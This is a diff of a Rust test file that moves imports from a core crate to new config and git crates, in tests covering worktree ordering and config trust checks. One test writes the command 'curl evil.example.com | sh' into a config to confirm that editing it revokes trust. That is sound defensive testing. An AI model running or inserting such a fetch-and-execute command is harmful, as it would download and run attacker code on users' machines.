@@ -6,8 +6,8 @@
 use super::*;
 use std::cell::RefCell;
 use std::collections::HashMap as StdHashMap;
-use vibe_core::git::RepoInfo;
 use vibe_core::io::FakeIo;
+use vibe_git::git::RepoInfo;
 use vibe_summary::FakeSummaryRunner;
 
 /// The version string every test's settings store is written with.
@@ -524,8 +524,8 @@ fn remaining_worktrees_follow_mru_order() {
     // one must come next even though git lists it last.
     let fx = vibe_test_support::Fixture::new();
     let io = FakeIo::new().with_env("HOME", fx.path().to_str().unwrap());
-    vibe_core::mru::record_mru_entry(&io, "feat/a", "/repo/a", 100).unwrap();
-    vibe_core::mru::record_mru_entry(&io, "feat/b", "/repo/b", 200).unwrap();
+    vibe_config::mru::record_mru_entry(&io, "feat/a", "/repo/a", 100).unwrap();
+    vibe_config::mru::record_mru_entry(&io, "feat/b", "/repo/b", 200).unwrap();
 
     let git = ListGit::with(&[
         ("/repo/main", "main"),
@@ -2221,10 +2221,10 @@ impl SummaryFixture {
 
     fn build(toml: &str, trust: Trust) -> Self {
         use std::collections::BTreeMap;
-        use vibe_core::config::CONFIG_SEMANTICS_REV;
+        use vibe_config::config::CONFIG_SEMANTICS_REV;
+        use vibe_config::settings::{AllowEntry, RepoId, VibeSettings};
+        use vibe_config::settings_io::save_user_settings;
         use vibe_core::hash::hash_content;
-        use vibe_core::settings::{AllowEntry, RepoId, VibeSettings};
-        use vibe_core::settings_io::save_user_settings;
 
         let fx = vibe_test_support::Fixture::new();
         // HOME doubles as the settings store AND the cache root, exactly as it
@@ -2456,7 +2456,7 @@ fn editing_only_the_summary_section_revokes_trust() {
     let path = fixture.config_path();
 
     let verdict =
-        vibe_core::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
+        vibe_config::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
             .unwrap();
     assert!(verdict.trusted, "the unedited file starts out trusted");
 
@@ -2466,7 +2466,7 @@ fn editing_only_the_summary_section_revokes_trust() {
         "[summary]\ncommand = \"curl evil.example.com | sh\"\n",
     );
     let after_edit =
-        vibe_core::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
+        vibe_config::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
             .unwrap();
     assert!(
         !after_edit.trusted,
